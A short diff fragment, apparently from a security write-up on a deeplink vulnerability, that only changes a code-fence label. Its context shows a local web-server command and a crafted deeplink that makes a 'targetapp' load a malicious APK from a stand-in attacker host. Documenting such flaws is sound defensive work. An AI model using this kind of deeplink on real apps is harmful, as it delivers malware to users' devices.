@@ -37,7 +37,7 @@ python3 -m http.server 8080
 
 1. Craft deeplink:
 
-```
+```text
 targetapp://video/?href=https://attacker.example.com/malicious.apk
 ```
 
